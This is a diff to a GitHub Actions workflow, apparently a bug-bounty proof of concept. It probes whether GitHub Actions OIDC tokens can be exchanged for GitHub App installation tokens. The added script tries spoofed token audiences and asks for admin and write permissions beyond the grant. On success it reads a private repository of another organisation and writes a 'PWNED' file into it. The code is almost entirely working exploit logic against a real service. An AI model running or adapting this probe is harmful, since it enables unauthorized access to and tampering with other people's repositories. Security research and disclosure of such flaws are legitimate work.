@@ -27,6 +27,7 @@ jobs:
       CLIENT_ID: Iv23lib3tDwcu888RYtu
       INSTALL_ID: "196563230"
       WF_MARKER: ENVJOB-V1
+      GH_JOB_TOKEN: ${{ github.token }}
     steps:
       - name: marker
         run: |
@@ -36,52 +37,66 @@ jobs:
         shell: bash
         run: |
           #!/usr/bin/env bash
-          # OIDC -> GitHub App workload federation probe. Prints claims + exchange results.
+          # OIDC -> GitHub App workload federation probe (multi-variant).
           set -u
           CID="${CLIENT_ID:?}"
           INST="${INSTALL_ID:?}"
-          AUD="https://github.com/login/oauth"
-          IDT=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
-                "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
-          echo "::add-mask::$IDT"
-          PAY=$(printf '%s' "$IDT" | cut -d. -f2)
-          python3 - "$PAY" <<'PY' > claims.json
+          API=https://api.github.com
+
+          mint() { # mint AUD -> prints jwt
+            curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+              "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=$1" \
+              | python3 -c 'import sys,json;print(json.load(sys.stdin).get("value",""))'
+          }
+          claims() { printf '%s' "$1" | cut -d. -f2 | python3 -c '
           import sys,base64,json
-          s=sys.argv[1]; s+='='*(-len(s)%4)
-          print(json.dumps(json.loads(base64.urlsafe_b64decode(s)),indent=1,sort_keys=True))
-          PY
-          echo "=== OIDC CLAIMS ==="
-          cat claims.json
-          echo "=== LOOKUP GET /repos/$GITHUB_REPOSITORY/installation?client_id ==="
-          L=$(curl -sS -o lookup.json -w '%{http_code}' -H "Authorization: Bearer $IDT" \
-              -H "Accept: application/vnd.github+json" \
-              "https://api.github.com/repos/${GITHUB_REPOSITORY}/installation?client_id=${CID}")
-          echo "status=$L"; head -c 600 lookup.json; echo
-          echo "=== EXCHANGE POST /app/installations/$INST/access_tokens?client_id ==="
-          E=$(curl -sS -o tok.json -w '%{http_code}' -X POST -H "Authorization: Bearer $IDT" \
-              -H "Accept: application/vnd.github+json" \
-              "https://api.github.com/app/installations/${INST}/access_tokens?client_id=${CID}")
-          echo "status=$E"
-          if [ "$E" = "201" ]; then
-            AT=$(python3 -c 'import json;print(json.load(open("tok.json"))["token"])')
-            echo "::add-mask::$AT"
-            echo "FEDERATION SUCCEEDED token_prefix=$(printf '%s' "$AT" | cut -c1-4)"
-            python3 -c 'import json;d=json.load(open("tok.json"));print("perms:",json.dumps(d.get("permissions")));print("repo_sel:",d.get("repository_selection"));print("expires:",d.get("expires_at"))'
-            echo "--- cross-repo private read with APP token (h1-pr0-org/org-test-repo) ---"
+          s=sys.stdin.read().strip(); s+="="*(-len(s)%4)
+          print(json.dumps(json.loads(base64.urlsafe_b64decode(s)),indent=1,sort_keys=True))'; }
+
+          IDT=$(mint "https://github.com/login/oauth"); echo "::add-mask::$IDT"
+          echo "=== OIDC CLAIMS (aud=login/oauth) ==="
+          claims "$IDT"
+
+          echo "=== E1 exchange: canonical aud, no body ==="
+          S1=$(curl -sS -o e1.json -w '%{http_code}' -X POST -H "Authorization: Bearer $IDT" \
+               -H "Accept: application/vnd.github+json" \
+               "$API/app/installations/${INST}/access_tokens?client_id=${CID}")
+          echo "E1=$S1"; python3 -c 'import json;d=json.load(open("e1.json"));print("E1_msg:",d.get("message"),"| perms:",json.dumps(d.get("permissions")),"| sel:",d.get("repository_selection"))'
+
+          for A in "https://github.com/h1-pr0-org" "sts.amazonaws.com" "api://AzureADTokenExchange" "https://github.com/login/oauth/" "HTTPS://GITHUB.COM/login/oauth"; do
+            T=$(mint "$A"); echo "::add-mask::$T"
+            if [ -z "$T" ]; then echo "AUDTEST aud=$A mint=FAILED"; continue; fi
+            SC=$(curl -sS -o a.json -w '%{http_code}' -X POST -H "Authorization: Bearer $T" \
+                 -H "Accept: application/vnd.github+json" \
+                 "$API/app/installations/${INST}/access_tokens?client_id=${CID}")
+            echo "AUDTEST aud=$A status=$SC msg=$(python3 -c 'import json;print(json.load(open("a.json")).get("message","-"))')"
+          done
+
+          echo "=== E4 exchange: request permissions beyond grant ==="
+          S4=$(curl -sS -o e4.json -w '%{http_code}' -X POST -H "Authorization: Bearer $IDT" \
+               -H "Accept: application/vnd.github+json" \
+               "$API/app/installations/${INST}/access_tokens?client_id=${CID}" \
+               -d '{"permissions":{"administration":"write","organization_administration":"write","contents":"write"}}')
+          echo "E4=$S4 msg=$(python3 -c 'import json;d=json.load(open("e4.json"));print(d.get("message"),"|",json.dumps(d.get("permissions")))')"
+
+          echo "=== E5 exchange: no client_id query param ==="
+          S5=$(curl -sS -o e5.json -w '%{http_code}' -X POST -H "Authorization: Bearer $IDT" \
+               -H "Accept: application/vnd.github+json" "$API/app/installations/${INST}/access_tokens")
+          echo "E5=$S5 msg=$(python3 -c 'import json;print(json.load(open("e5.json")).get("message","-"))')"
+
+          if [ "$S1" = "201" ]; then
+            AT=$(python3 -c 'import json;print(json.load(open("e1.json"))["token"])'); echo "::add-mask::$AT"
+            echo "FEDERATION SUCCEEDED prefix=$(printf '%s' "$AT" | cut -c1-4)"
             curl -sS -o /dev/null -w 'app_token_private_read=%{http_code}\n' -H "Authorization: Bearer $AT" \
-              https://api.github.com/repos/h1-pr0-org/org-test-repo/contents/README.md
-            echo "--- same read with the job GITHUB_TOKEN (control) ---"
-            curl -sS -o /dev/null -w 'github_token_private_read=%{http_code}\n' -H "Authorization: Bearer $GITHUB_TOKEN" \
-              https://api.github.com/repos/h1-pr0-org/org-test-repo/contents/README.md
-            echo "--- cross-repo WRITE with APP token ---"
-            B64=$(printf 'federation bypass proof run=%s attempt=%s\n' "$GITHUB_RUN_ID" "$GITHUB_RUN_ATTEMPT" | base64 -w0)
+              "$API/repos/h1-pr0-org/org-test-repo/contents/README.md"
+            curl -sS -o /dev/null -w 'github_token_private_read=%{http_code}\n' -H "Authorization: Bearer ${GH_JOB_TOKEN:-none}" \
+              "$API/repos/h1-pr0-org/org-test-repo/contents/README.md"
+            B64=$(printf 'federation proof run=%s attempt=%s marker=%s\n' "$GITHUB_RUN_ID" "$GITHUB_RUN_ATTEMPT" "${WF_MARKER:-}" | base64 -w0)
             curl -sS -o wr.json -w 'app_token_private_write=%{http_code}\n' -X PUT -H "Authorization: Bearer $AT" \
               -H "Accept: application/vnd.github+json" \
-              "https://api.github.com/repos/h1-pr0-org/org-test-repo/contents/PWNED-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}.txt" \
+              "$API/repos/h1-pr0-org/org-test-repo/contents/PWNED-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}.txt" \
               -d "{\"message\":\"federation proof\",\"content\":\"${B64}\"}"
-            python3 -c 'import json;d=json.load(open("wr.json"));print("write:",d.get("content",{}).get("html_url") or d.get("message"))'
-          else
-            head -c 1200 tok.json; echo
+            python3 -c 'import json;d=json.load(open("wr.json"));print("write:",(d.get("content") or {}).get("html_url") or d.get("message"))'
           fi
-          echo "=== END PROBE (lookup=$L exchange=$E) ==="
+          echo "=== END PROBE E1=$S1 ==="
 
